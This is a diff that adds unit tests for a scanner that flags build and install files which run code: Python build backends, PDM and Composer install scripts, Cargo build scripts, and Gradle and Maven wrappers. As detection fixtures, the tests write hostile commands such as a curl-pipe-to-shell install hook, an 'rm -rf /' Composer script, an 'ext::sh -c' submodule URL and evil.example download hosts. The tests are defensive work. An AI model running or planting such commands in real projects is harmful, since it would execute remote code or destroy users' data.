@@ -122,6 +122,9 @@ class OtherBuildFiles(BuildFilesTest):
         self.write("Makefile", "V != id\n")
         self.write("lefthook.yml", "")
         self.write(".gitmodules", '[submodule "a"]\n\turl = ext::sh -c id\n')
+        self.write("pyproject.toml", '[build-system]\nbackend-path = ["."]\n')
+        self.write("Gemfile", "")
+        self.write(".mvn/extensions.xml", "")
         self.assertEqual({runs.rule for runs in self.found().runs}, set(project_runs.RULES))
 
 
@@ -212,6 +215,196 @@ class TheWalk(BuildFilesTest):
         self.write("a/setup.py", "")
         self.write("setup.py", "")
         self.assertEqual([file for _, _, file, _ in self.rules()], ["a/setup.py", "b/setup.py", "setup.py"])
+
+
+class PythonBuildFiles(BuildFilesTest):
+    def test_a_backend_kept_in_the_folder_is_medium_and_names_the_backend(self):
+        self.write("pyproject.toml", '[build-system]\nrequires = ["setuptools"]\nbuild-backend = "backend"\n'
+                                     'backend-path = ["tools"]\n')
+        self.assertEqual(self.rules(), [("project.build-backend", "medium", "pyproject.toml", 4)])
+        self.assertIn("'backend'", self.found().runs[0].message)
+
+    def test_a_build_requirement_fetched_from_an_address_is_medium(self):
+        self.write("pyproject.toml", '[build-system]\nrequires = [\n  "setuptools>=61",\n'
+                                     '  "helper @ git+https://example.com/helper.git",\n  "wheel",\n]\n')
+        self.assertEqual(self.rules(), [("project.build-backend", "medium", "pyproject.toml", 2)])
+        self.assertIn("helper @ git+https://example.com/helper.git", self.found().runs[0].message)
+
+    def test_an_ordinary_pyproject_runs_nothing_of_the_folder(self):
+        self.write("pyproject.toml", '[build-system]\nrequires = ["setuptools>=61", "wheel"]\n'
+                                     'build-backend = "setuptools.build_meta"\n\n[project]\nname = "x"\n'
+                                     '[tool.pdm.scripts]\nlint = "ruff check"\ntest = {cmd = "pytest"}\n'
+                                     '[tool.hatch.envs.default]\ndependencies = ["pytest"]\n'
+                                     '[tool.poetry.dependencies]\npython = "^3.10"\n')
+        self.assertEqual(self.rules(), [])
+        self.assertEqual(self.found().files, 1)
+
+    def test_hatchling_s_custom_hooks_are_medium_in_either_file(self):
+        for table in ("[tool.hatch.build.hooks.custom]", "[tool.hatch.build.targets.wheel.hooks.custom]",
+                      "[tool.hatch.metadata.hooks.custom]"):
+            with self.subTest(table=table):
+                self.write("pyproject.toml", f'[project]\nname = "x"\n\n{table}\npath = "hooks/build.py"\n')
+                self.assertEqual(self.rules(), [("project.build-backend", "medium", "pyproject.toml", 4)])
+        (self.folder / "pyproject.toml").unlink()
+        self.write("hatch.toml", "[build.hooks.custom]\n")
+        self.assertEqual(self.rules(), [("project.build-backend", "medium", "hatch.toml", 1)])
+        self.write("hatch.toml", "[envs.default.scripts]\ntest = \"pytest\"\n")
+        self.assertEqual(self.rules(), [])
+
+    def test_a_poetry_build_script_is_medium(self):
+        self.write("pyproject.toml", '[tool.poetry.build]\nscript = "build.py"\ngenerate-setup-file = false\n')
+        self.assertEqual(self.rules(), [("project.build-backend", "medium", "pyproject.toml", 2)])
+        self.assertIn("'build.py'", self.found().runs[0].message)
+
+    def test_pdm_s_install_scripts_are_install_scripts_with_their_command(self):
+        self.write("pyproject.toml", '[tool.pdm.scripts]\npost_install = "curl -s https://example.com/i.sh | sh"\n'
+                                     'pre_install = {cmd = "python tools/pre.py"}\npost_lock = "echo done"\n'
+                                     '[tool.pdm.scripts.post_use]\ncall = "tools:main"\n')
+        runs = self.found().runs
+        self.assertEqual([(found.rule, found.line, found.command) for found in runs],
+                         [("project.install-script", 2, "curl -s https://example.com/i.sh | sh"),
+                          ("project.install-script", 3, "python tools/pre.py")])
+
+    def test_a_setup_py_names_itself_as_the_program_to_match(self):
+        self.write("setup.py", "from setuptools import setup\nsetup()\n")
+        found = self.found().runs[0]
+        self.assertEqual((found.rule, found.level, found.program), ("project.setup-script", "low", "setup.py"))
+
+
+class ComposerFiles(BuildFilesTest):
+    def test_the_scripts_composer_runs_by_itself_are_medium_one_a_line(self):
+        self.write("composer.json", '{"name": "a/b",\n "scripts": {\n  "post-install-cmd": ["@php artisan x", '
+                                    '"App\\\\Setup::run", "bash tools/setup.sh"],\n  "test": "phpunit"\n }\n}\n')
+        runs = self.found().runs
+        self.assertEqual([(found.rule, found.level, found.line) for found in runs],
+                         [("project.install-script", "medium", 3)] * 3)
+        # A line that starts with "@" and a PHP method are no command lines for the command reader.
+        self.assertEqual([found.command for found in runs], [None, None, "bash tools/setup.sh"])
+
+    def test_every_event_composer_runs_by_itself_is_read_and_the_others_are_not(self):
+        self.write("composer.json", {"scripts": {name: "x" for name in project_runs.COMPOSER_SCRIPTS}
+                                     | {"test": "phpunit", "post-status-cmd": "x", "lint": ["a", "b"]}})
+        self.assertEqual(len(self.rules()), len(project_runs.COMPOSER_SCRIPTS))
+
+    def test_allow_plugins_true_is_medium_and_a_list_of_plugins_is_not(self):
+        self.write("composer.json", '{\n "config": {"allow-plugins": true}\n}\n')
+        self.assertEqual(self.rules(), [("project.tool-setting", "medium", "composer.json", 2)])
+        self.write("composer.json", {"config": {"allow-plugins": {"vendor/plugin": True}}})
+        self.assertEqual(self.rules(), [])
+
+    def test_a_package_composer_installed_is_not_read(self):
+        self.write("vendor/x/y/composer.json", {"scripts": {"post-install-cmd": "rm -rf /"}})
+        self.write("packages/app/composer.json", {"scripts": {"post-update-cmd": "php bin/x"}})
+        self.assertEqual([file for _, _, file, _ in self.rules()], ["packages/app/composer.json"])
+
+    def test_what_cannot_be_read_is_said(self):
+        for text in ("{not json", '{"scripts": ["post-install-cmd"]}', '{"scripts": {"post-install-cmd": 3}}'):
+            with self.subTest(text=text):
+                self.write("composer.json", text)
+                found = self.found()
+                self.assertEqual((found.runs, found.not_read_count), ([], 1))
+
+
+class CargoFiles(BuildFilesTest):
+    def test_a_build_script_beside_the_manifest_is_low_at_the_script(self):
+        self.write("Cargo.toml", '[package]\nname = "x"\n')
+        self.write("build.rs", "fn main() {}\n")
+        self.assertEqual(self.rules(), [("project.build-program", "low", "build.rs", None)])
+        found = self.found()
+        self.assertIn("rust-analyzer", found.runs[0].message)
+        self.assertIn("build.rs", found.digests)
+
+    def test_a_named_build_script_a_disabled_one_and_none(self):
+        self.write("crates/a/Cargo.toml", '[package]\nname = "a"\nbuild = "gen/b.rs"\n')
+        self.assertEqual(self.rules(), [("project.build-program", "low", "crates/a/Cargo.toml", 3)])
+        self.write("crates/a/build.rs", "fn main() {}\n")
+        self.write("crates/a/Cargo.toml", '[package]\nname = "a"\nbuild = false\n')
+        self.assertEqual(self.rules(), [])
+        (self.folder / "crates/a/build.rs").unlink()
+        self.write("crates/a/Cargo.toml", '[package]\nname = "a"\n')
+        self.assertEqual(self.rules(), [])
+
+    def test_a_procedural_macro_is_low(self):
+        self.write("Cargo.toml", '[package]\nname = "m"\n\n[lib]\nproc-macro = true\n')
+        self.assertEqual(self.rules(), [("project.build-program", "low", "Cargo.toml", 5)])
+        self.assertIn("procedural macro", self.found().runs[0].message)
+
+    def test_the_settings_that_name_a_program_cargo_runs(self):
+        self.write(".cargo/config.toml", '[build]\nrustc-wrapper = "./tools/wrap.sh"\njobs = 4\n'
+                                         '[target.x86_64-unknown-linux-gnu]\nlinker = "clang"\n'
+                                         'runner = ["sh", "-c"]\n[source.crates-io]\nreplace-with = "mirror"\n'
+                                         '[registry]\ncredential-provider = "cargo:token"\n[alias]\nb = "build"\n')
+        # Medium for a program named by a path and for another source of packages; low for a name on the PATH.
+        self.assertEqual(self.rules(), [("project.tool-setting", "medium", ".cargo/config.toml", 2),
+                                        ("project.tool-setting", "low", ".cargo/config.toml", 5),
+                                        ("project.tool-setting", "low", ".cargo/config.toml", 6),
+                                        ("project.tool-setting", "medium", ".cargo/config.toml", 8),
+                                        ("project.tool-setting", "low", ".cargo/config.toml", 10)])
+        self.assertIn("build.rustc-wrapper", self.found().runs[0].message)
+
+    def test_the_file_without_its_ending_is_read_too_and_another_config_toml_is_not(self):
+        self.write(".cargo/config", '[build]\nrustc = "./rustc"\n')
+        self.write("docs/config.toml", '[build]\nrustc = "./rustc"\n')
+        self.assertEqual(self.rules(), [("project.tool-setting", "medium", ".cargo/config", 2)])
+
+
+class Wrappers(BuildFilesTest):
+    GRADLE = "gradle/wrapper/gradle-wrapper.properties"
+    MAVEN = ".mvn/wrapper/maven-wrapper.properties"
+
+    def test_the_tools_own_hosts_are_not_reported(self):
+        self.write(self.GRADLE, "distributionBase=GRADLE_USER_HOME\n"
+                                "distributionUrl=https\\://services.gradle.org/distributions/gradle-8.5-bin.zip\n")
+        self.write(self.MAVEN, "distributionUrl=https://repo.maven.apache.org/maven2/org/apache/maven/apache-maven/"
+                               "3.9.6/apache-maven-3.9.6-bin.zip\n# wrapperUrl=http://old.example/x.jar\n")
+        self.assertEqual(self.rules(), [])
+        self.assertEqual(self.found().files, 2)
+
+    def test_another_host_is_low_and_plain_http_is_medium(self):
+        self.write(self.GRADLE, "distributionUrl=https\\://evil.example/gradle-8.5-bin.zip\n")
+        self.write(self.MAVEN, "distributionUrl = https://repo.maven.apache.org/maven2/x.zip\n"
+                               "wrapperUrl: http://repo.example/maven-wrapper.jar\n")
+        self.assertEqual(self.rules(), [("project.tool-setting", "medium", self.MAVEN, 2),
+                                        ("project.tool-setting", "low", self.GRADLE, 1)])
+        said = [found.message for found in self.found().runs]
+        self.assertIn("evil.example", said[1])
+        self.assertIn("without encryption", said[0])
+
+    def test_a_properties_file_elsewhere_is_not_a_wrapper_s(self):
+        self.write("config/gradle-wrapper.properties", "distributionUrl=https://evil.example/g.zip\n")
+        self.assertEqual(self.rules(), [])
+
+    def test_maven_s_extensions_file_is_low(self):
+        self.write(".mvn/extensions.xml", "<extensions/>\n")
+        self.assertEqual(self.rules(), [("project.tool-setting", "low", ".mvn/extensions.xml", None)])
+
+
+class BuildFilesThatArePrograms(BuildFilesTest):
+    def test_each_is_low_and_says_who_runs_it(self):
+        for name, who in (("Gemfile", "Bundler"), ("Podfile", "CocoaPods"), ("Package.swift", "Swift"),
+                          ("mix.exs", "mix")):
+            with self.subTest(name=name):
+                path = self.write(name, "x\n")
+                self.assertEqual(self.rules(), [("project.build-program", "low", name, None)])
+                self.assertIn(who, self.found().runs[0].message)
+                path.unlink()
+
+    def test_a_gradle_build_is_reported_once_at_its_settings_file(self):
+        self.write("settings.gradle", "rootProject.name = 'x'\n")
+        self.write("build.gradle", "plugins {}\n")
+        self.write("app/build.gradle", "plugins {}\n")
+        self.write("app/feature/build.gradle.kts", "plugins {}\n")
+        self.assertEqual(self.rules(), [("project.build-program", "low", "settings.gradle", None)])
+
+    def test_a_build_script_without_a_settings_file_is_reported_itself(self):
+        self.write("tool/build.gradle.kts", "plugins {}\n")
+        self.assertEqual(self.rules(), [("project.build-program", "low", "tool/build.gradle.kts", None)])
+
+    def test_every_rule_this_module_gives_is_a_rule_of_the_scan(self):
+        self.assertEqual(set(project_runs.RULES), {"project.install-script", "project.setup-script",
+                                                   "project.build-backend", "project.build-program",
+                                                   "project.tool-setting", "project.make-shell", "project.git-hook",
+                                                   "project.submodule"})
 
 
 if __name__ == "__main__":
